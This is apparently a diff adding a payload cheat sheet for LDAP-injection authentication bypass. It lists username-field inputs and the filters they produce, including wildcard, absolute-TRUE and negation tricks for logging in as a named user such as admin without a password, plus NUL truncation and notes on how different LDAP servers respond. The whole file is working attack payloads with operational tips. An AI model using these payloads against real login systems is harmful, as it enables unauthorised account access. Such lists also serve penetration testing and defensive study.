@@ -1,0 +1,30 @@
+# LDAP-injection authentication-bypass payloads. Format: what you type -> the resulting filter.
+# Filters are prefix-notation; (&)=absolute TRUE, (|)=absolute FALSE, * = wildcard. Send ONE valid filter.
+# Put these in the USERNAME field (password usually irrelevant — LDAP hashes it anyway).
+
+# --- both-wildcards (works when the filter is (&(user=USER)(password=PASS)) and * matches) ---
+user=*        password=*        -> (&(user=*)(password=*))
+
+# --- inject an absolute-TRUE group ---
+user=*)(&                       -> (&(user=*)(&)(password=...))
+username=*   password=*)(&      -> (&(user=*)(password=*)(&))
+
+# --- OR / TRUE-FALSE logic to authenticate a NAMED user without the password ---
+user=*)(|(&      pass=pwd)      -> (&(user=*)(|(&)(pass=pwd))
+user=*)(|(password=*   password=test)  -> (&(user=*)(|(password=*)(password=test))
+username=admin))(|(|   password=any    -> (&(uid=admin))(|(|)(webpassword=any))
+
+# --- the workhorse: )(!(&(|  -> !FALSE = TRUE -> logs in as the named user ---
+username=admin)(!(&(|   pass=any))      -> (&(uid=admin)(!(&(|)(webpassword=any))))
+user=admin)(!(&(1=0     pass=q))        -> (&(uid=admin)(!(&(1=0)(userPassword=q))))
+
+# --- close+reopen filter, exploit first-filter-only servers (OpenLDAP) ---
+user=*)(uid=*))(|(uid=*   pass=password -> (&(uid=*)(uid=*))(|(uid=*)(userPassword={MD5}X03MO1qnZdYdgyfeuILPmQ==))
+user=admin)(&)  password=pwd            -> (&(user=admin)(&))(password=pwd)   # may error on ADAM/LDS
+
+# --- NUL truncation: cut everything after your injection (%00 / \00) ---
+user=*))%00     pass=any                -> (&(user=*))%00   # nothing after is executed
+
+# NOTE: (&) TRUE and (|) FALSE. `!(FALSE)` = TRUE. Reconstruct the resulting filter before sending;
+# a malformed filter throws an error instead of matching. Server behavior on 2 filters:
+#   OpenLDAP=first only | ADAM/MS-LDS=error | SunOne 5.0=both.
